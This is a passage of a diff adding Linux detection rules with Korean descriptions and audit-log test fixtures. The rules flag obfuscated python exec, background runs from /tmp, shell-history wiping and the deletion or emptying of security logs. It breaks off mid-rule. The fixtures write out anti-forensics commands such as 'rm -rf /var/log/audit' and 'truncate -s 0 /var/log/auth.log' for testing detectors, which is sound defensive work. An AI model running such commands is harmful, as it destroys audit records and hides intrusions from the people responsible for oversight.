+        type=PATH msg=audit(1764706378.054:8054): item=0 name="/usr/bin/xterm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706378.054:8054):
+- key: lnx-python-exec-base64
+  title: python 으로 base64 로 숨긴 코드를 실행
+  description: python -c 안에서 base64 해독(b64decode) 결과를 exec/eval 로 실행했다. 실제 코드를 숨기는 난독화 기법이다.
+  level: high
+  tags: [attack.execution, attack.defense_evasion, attack.t1059.006, attack.t1140]
+  detection:
+    sel: {Image|contains: /python, CommandLine|contains: b64decode}
+    sel_x:
+      CommandLine|contains: [exec(, eval(]
+    condition: sel and sel_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706385.055:8055): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8055 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706385.055:8055): argc=3 a0="python3" a1="-c" a2=696D706F7274206261736536343B65786563286261736536342E6236346465636F6465282E2E2E2929
+        type=CWD msg=audit(1764706385.055:8055): cwd="/root"
+        type=PATH msg=audit(1764706385.055:8055): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706385.055:8055):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706392.056:8056): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8056 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706392.056:8056): argc=3 a0="python3" a1="-c" a2=696D706F7274206261736536343B207072696E74286261736536342E6236346465636F6465282761476B3D272929
+        type=CWD msg=audit(1764706392.056:8056): cwd="/root"
+        type=PATH msg=audit(1764706392.056:8056): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706392.056:8056):
+- key: lnx-background-run-from-tmp
+  title: nohup/setsid 로 임시 폴더 프로그램을 백그라운드 실행
+  description: nohup·setsid 로 /tmp, /dev/shm 의 프로그램을 접속이 끊겨도 계속 돌게 실행했다. 채굴기·백도어를 상주시키는 흔한 방식이다.
+  level: high
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel:
+      Image|endswith: [/nohup, /setsid, /screen, /tmux]
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706399.057:8057): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8057 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nohup" exe="/usr/bin/nohup" key="exec"
+        type=EXECVE msg=audit(1764706399.057:8057): argc=3 a0="nohup" a1="/tmp/.x" a2="-B"
+        type=CWD msg=audit(1764706399.057:8057): cwd="/root"
+        type=PATH msg=audit(1764706399.057:8057): item=0 name="/usr/bin/nohup" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706399.057:8057):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706406.058:8058): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8058 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="setsid" exe="/usr/bin/setsid" key="exec"
+        type=EXECVE msg=audit(1764706406.058:8058): argc=2 a0="setsid" a1="/dev/shm/kd"
+        type=CWD msg=audit(1764706406.058:8058): cwd="/root"
+        type=PATH msg=audit(1764706406.058:8058): item=0 name="/usr/bin/setsid" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706406.058:8058):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706413.059:8059): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8059 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nohup" exe="/usr/bin/nohup" key="exec"
+        type=EXECVE msg=audit(1764706413.059:8059): argc=4 a0="nohup" a1="/usr/local/bin/app" a2="--config" a3="/etc/app.yml"
+        type=CWD msg=audit(1764706413.059:8059): cwd="/root"
+        type=PATH msg=audit(1764706413.059:8059): item=0 name="/usr/bin/nohup" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706413.059:8059):
+- key: lnx-history-clear-cmd
+  title: 셸 명령 기록(history) 지우기
+  description: history -c 또는 history -w /dev/null 로 지금까지 입력한 명령 기록을 지웠다. 침입자가 자신이 한 일을 숨기려는 행동이다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1070.003]
+  detection:
+    sel:
+      CommandLine|contains: [history -c, history -cw, history -w /dev/null, history -d]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706420.060:8060): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8060 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706420.060:8060): argc=3 a0="bash" a1="-c" a2=686973746F7279202D632026262065786974
+        type=CWD msg=audit(1764706420.060:8060): cwd="/root"
+        type=PATH msg=audit(1764706420.060:8060): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706420.060:8060):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/bash -c history -c'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706427.061:8061): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8061 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706427.061:8061): argc=3 a0="bash" a1="-c" a2=686973746F7279207C207461696C202D3230
+        type=CWD msg=audit(1764706427.061:8061): cwd="/root"
+        type=PATH msg=audit(1764706427.061:8061): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706427.061:8061):
+- key: lnx-history-file-delete
+  title: 셸 명령 기록 파일 삭제
+  description: rm/shred/truncate 로 .bash_history 같은 명령 기록 파일을 지웠다. 침입 흔적을 없애려는 행동이다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.003]
+  detection:
+    sel:
+      Image|endswith: [/rm, /shred, /unlink, /truncate, /srm, /wipe]
+      CommandLine|contains: [.bash_history, .zsh_history, .sh_history, .history, .mysql_history, .psql_history, .python_history]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706434.062:8062): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8062 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706434.062:8062): argc=3 a0="rm" a1="-f" a2="/root/.bash_history"
+        type=CWD msg=audit(1764706434.062:8062): cwd="/root"
+        type=PATH msg=audit(1764706434.062:8062): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706434.062:8062):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/shred -u /home/bob/.bash_history'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706441.063:8063): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8063 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706441.063:8063): argc=3 a0="rm" a1="-f" a2="/tmp/history_export.csv"
+        type=CWD msg=audit(1764706441.063:8063): cwd="/root"
+        type=PATH msg=audit(1764706441.063:8063): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706441.063:8063):
+- key: lnx-history-symlink-devnull
+  title: 명령 기록 파일을 /dev/null 로 연결
+  description: ln 으로 .bash_history 를 /dev/null 에 연결해 앞으로 입력하는 명령이 기록되지 않게 했다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.003, attack.t1562.003]
+  detection:
+    sel: {Image|endswith: /ln, CommandLine|contains: /dev/null}
+    sel_h: {CommandLine|contains: history}
+    condition: sel and sel_h
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706448.064:8064): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8064 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ln" exe="/usr/bin/ln" key="exec"
+        type=EXECVE msg=audit(1764706448.064:8064): argc=4 a0="ln" a1="-sf" a2="/dev/null" a3="/root/.bash_history"
+        type=CWD msg=audit(1764706448.064:8064): cwd="/root"
+        type=PATH msg=audit(1764706448.064:8064): item=0 name="/usr/bin/ln" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706448.064:8064):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706455.065:8065): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8065 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ln" exe="/usr/bin/ln" key="exec"
+        type=EXECVE msg=audit(1764706455.065:8065): argc=4 a0="ln" a1="-sf" a2="/etc/nginx/sites-available/shop" a3="/etc/nginx/sites-enabled/shop"
+        type=CWD msg=audit(1764706455.065:8065): cwd="/root"
+        type=PATH msg=audit(1764706455.065:8065): item=0 name="/usr/bin/ln" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706455.065:8065):
+- key: lnx-histfile-disable
+  title: 명령 기록 기능 끄기 (HISTFILE/HISTSIZE)
+  description: unset HISTFILE, HISTSIZE=0, set +o history 등으로 셸 명령이 기록되지 않게 했다. 침입자가 작업 전에 흔적을 남기지 않으려 할 때 쓴다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.003]
+  detection:
+    sel:
+      CommandLine|contains: [unset HISTFILE, HISTFILE=/dev/null, HISTSIZE=0, HISTFILESIZE=0, set +o history, HISTCONTROL=ignorespace]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706462.066:8066): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8066 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706462.066:8066): argc=3 a0="bash" a1="-c" a2=756E736574204849535446494C453B206964
+        type=CWD msg=audit(1764706462.066:8066): cwd="/root"
+        type=PATH msg=audit(1764706462.066:8066): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706462.066:8066):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/env HISTFILE=/dev/null /bin/bash'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706469.067:8067): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8067 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706469.067:8067): argc=3 a0="bash" a1="-c" a2=6578706F7274204849535453495A453D3130303030
+        type=CWD msg=audit(1764706469.067:8067): cwd="/root"
+        type=PATH msg=audit(1764706469.067:8067): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706469.067:8067):
+- key: lnx-security-log-delete-cmd
+  title: 보안 로그 파일 삭제 명령
+  description: rm/shred/unlink 로 auth.log, secure, wtmp, audit 로그처럼 접속·감사 기록이 담긴 로그를 지웠다. 침입 흔적을 지우는 행동이다. (압축된 오래된 로그 정리는 제외)
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.002]
+  detection:
+    sel:
+      Image|endswith: [/rm, /shred, /unlink, /srm, /wipe]
+      CommandLine|contains: /var/log/
+    sel_n:
+      CommandLine|contains: [auth.log, /var/log/secure, /var/log/syslog, /var/log/messages, wtmp, btmp, lastlog, /var/log/audit, kern.log]
+    filter: {CommandLine|re: \.(gz|xz|bz2|zst|\d+)(\s|$)}
+    condition: sel and sel_n and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706476.068:8068): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8068 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706476.068:8068): argc=3 a0="rm" a1="-f" a2="/var/log/auth.log"
+        type=CWD msg=audit(1764706476.068:8068): cwd="/root"
+        type=PATH msg=audit(1764706476.068:8068): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706476.068:8068):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/rm -rf /var/log/audit'}
+    - audit: |-
+        type=SYSCALL msg=audit(1764706483.069:8069): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8069 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="shred" exe="/usr/bin/shred" key="exec"
+        type=EXECVE msg=audit(1764706483.069:8069): argc=3 a0="shred" a1="-zu" a2="/var/log/wtmp"
+        type=CWD msg=audit(1764706483.069:8069): cwd="/root"
+        type=PATH msg=audit(1764706483.069:8069): item=0 name="/usr/bin/shred" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706483.069:8069):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706490.070:8070): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8070 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706490.070:8070): argc=3 a0="rm" a1="-f" a2="/var/log/auth.log.4.gz"
+        type=CWD msg=audit(1764706490.070:8070): cwd="/root"
+        type=PATH msg=audit(1764706490.070:8070): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706490.070:8070):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706497.071:8071): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8071 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706497.071:8071): argc=3 a0="rm" a1="-f" a2="/var/log/nginx/access.log.15.gz"
+        type=CWD msg=audit(1764706497.071:8071): cwd="/root"
+        type=PATH msg=audit(1764706497.071:8071): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706497.071:8071):
+- key: lnx-security-log-truncate
+  title: 보안 로그 파일 내용 비우기 (truncate)
+  description: truncate -s 0 으로 auth.log·syslog·wtmp 같은 보안 로그 내용을 비웠다. 파일은 남기고 기록만 지워 눈에 덜 띄게 흔적을 없애는 수법이다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.002]
+  detection:
+    sel: {Image|endswith: /truncate, CommandLine|contains: /var/log/}
+    sel_n:
+      CommandLine|contains: [auth.log, /var/log/secure, /var/log/syslog, /var/log/messages, wtmp, btmp, lastlog, /var/log/audit, kern.log]
+    condition: sel and sel_n
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706504.072:8072): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8072 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="truncate" exe="/usr/bin/truncate" key="exec"
+        type=EXECVE msg=audit(1764706504.072:8072): argc=4 a0="truncate" a1="-s" a2="0" a3="/var/log/auth.log"
+        type=CWD msg=audit(1764706504.072:8072): cwd="/root"
+        type=PATH msg=audit(1764706504.072:8072): item=0 name="/usr/bin/truncate" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706504.072:8072):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/truncate --size=0 /var/log/wtmp'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706511.073:8073): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8073 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="truncate" exe="/usr/bin/truncate" key="exec"
+        type=EXECVE msg=audit(1764706511.073:8073): argc=4 a0="truncate" a1="-s" a2="0" a3="/var/log/myapp/debug.log"
+        type=CWD msg=audit(1764706511.073:8073): cwd="/root"
+        type=PATH msg=audit(1764706511.073:8073): item=0 name="/usr/bin/truncate" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706511.073:8073):
+- key: lnx-security-log-redirect-empty
+  title: 리다이렉트로 보안 로그 내용 지우기
+  description: '''> /var/log/auth.log'', ''cat /dev/null > ...'' 처럼 셸 리다이렉트로 보안 로그 파일을 비웠다. 침입자가 접속·명령 기록을 지울 때 쓰는 방법이다.'
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.002]
+  detection:
+    sel: {CommandLine|re: '(?:^|[^>])>\s*/var/log/(?:auth\.log|secure|syslog|messages|wtmp|btmp|lastlog|kern\.log|audit/audit\.log)(?:\s|;|$)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706518.074:8074): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8074 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706518.074:8074): argc=3 a0="bash" a1="-c" a2=636174202F6465762F6E756C6C203E202F7661722F6C6F672F617574682E6C6F67
+        type=CWD msg=audit(1764706518.074:8074): cwd="/root"
+        type=PATH msg=audit(1764706518.074:8074): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706518.074:8074):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706525.075:8075): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8075 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706525.075:8075): argc=3 a0="sh" a1="-c" a2=3E2F7661722F6C6F672F77746D703B203E2F7661722F6C6F672F62746D70
+        type=CWD msg=audit(1764706525.075:8075): cwd="/root"
+        type=PATH msg=audit(1764706525.075:8075): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706525.075:8075):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706532.076:8076): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8076 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706532.076:8076): argc=3 a0="sh" a1="-c" a2=677265702073736864202F7661722F6C6F672F617574682E6C6F67203E202F746D702F7373682D7265706F72742E747874
+        type=CWD msg=audit(1764706532.076:8076): cwd="/root"
+        type=PATH msg=audit(1764706532.076:8076): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706532.076:8076):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706539.077:8077): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8077 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706539.077:8077): argc=3 a0="sh" a1="-c" a2=6563686F2074657374203E3E202F7661722F6C6F672F7379736C6F67
+        type=CWD msg=audit(1764706539.077:8077): cwd="/root"
+        type=PATH msg=audit(1764706539.077:8077): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706539.077:8077):
+- key: lnx-security-log-unlink-auditd
+  title: '감사 기록: 보안 로그 파일이 지워짐'
+  description: auditd 가 auth.log·secure·wtmp·audit.log 같은 보안 로그 파일의 삭제를 기록했다(logrotate 가 지운 경우 제외). 침입 흔적 지우기일 수 있다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.002]
+  logsource: {product: linux, service: auditd}
+  detection:
+    sel:
+      syscall_name: [unlink, unlinkat]
+      deleted|endswith: [/auth.log, /secure, /syslog, /messages, /wtmp, /btmp, /lastlog, /audit.log, /kern.log]
+    filter:
+      exe|endswith: [/logrotate, /rsyslogd, /auditd]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706546.078:8078): arch=c000003e syscall=263 success=yes exit=0 a0=ffffff9c a1=7ffd1a2b a2=0 a3=0 items=2 ppid=1200 pid=8078 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="logdel"
+        type=CWD msg=audit(1764706546.078:8078): cwd="/root"
+        type=PATH msg=audit(1764706546.078:8078): item=0 name="/var/log/" inode=400 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706546.078:8078): item=1 name="/var/log/auth.log" inode=401 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=EOE msg=audit(1764706546.078:8078):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706553.079:8079): arch=c000003e syscall=263 success=yes exit=0 a0=ffffff9c a1=7ffd1a2b a2=0 a3=0 items=2 ppid=1200 pid=8079 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="logdel"
+        type=CWD msg=audit(1764706553.079:8079): cwd="/root"
+        type=PATH msg=audit(1764706553.079:8079): item=0 name="/var/log/audit/" inode=400 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706553.079:8079): item=1 name="/var/log/audit/audit.log" inode=401 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=EOE msg=audit(1764706553.079:8079):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706560.080:8080): arch=c000003e syscall=263 success=yes exit=0 a0=ffffff9c a1=7ffd1a2b a2=0 a3=0 items=2 ppid=1200 pid=8080 auid=4294967295 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=(none) ses=4294967295 comm="logrotate" exe="/usr/sbin/logrotate" key="logdel"
+        type=CWD msg=audit(1764706560.080:8080): cwd="/root"
+        type=PATH msg=audit(1764706560.080:8080): item=0 name="/var/log/" inode=400 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706560.080:8080): item=1 name="/var/log/auth.log.4.gz" inode=401 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=EOE msg=audit(1764706560.080:8080):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706567.081:8081): arch=c000003e syscall=263 success=yes exit=0 a0=ffffff9c a1=7ffd1a2b a2=0 a3=0 items=2 ppid=1200 pid=8081 auid=4294967295 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=(none) ses=4294967295 comm="logrotate" exe="/usr/sbin/logrotate" key="logdel"
+        type=CWD msg=audit(1764706567.081:8081): cwd="/root"
+        type=PATH msg=audit(1764706567.081:8081): item=0 name="/var/log/" inode=400 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706567.081:8081): item=1 name="/var/log/syslog" inode=401 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=EOE msg=audit(1764706567.081:8081):
+- key: lnx-wtmp-utmpdump-restore
+  title: 로그인 기록(wtmp)을 utmpdump 로 고쳐 쓰기
+  description: utmpdump -r 로 텍스트를 다시 로그인 기록 파일로 만들었다. last 명령에 보이는 접속 기록에서 특정 줄만 지우는 조작에 쓰인다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1070.002]
+  detection:
+    sel: {CommandLine|contains: utmpdump}
+    sel_r:
+      CommandLine|contains: [' -r', --reverse]
+    condition: sel and sel_r
+  tests:
+    match:
+    - audit: |-
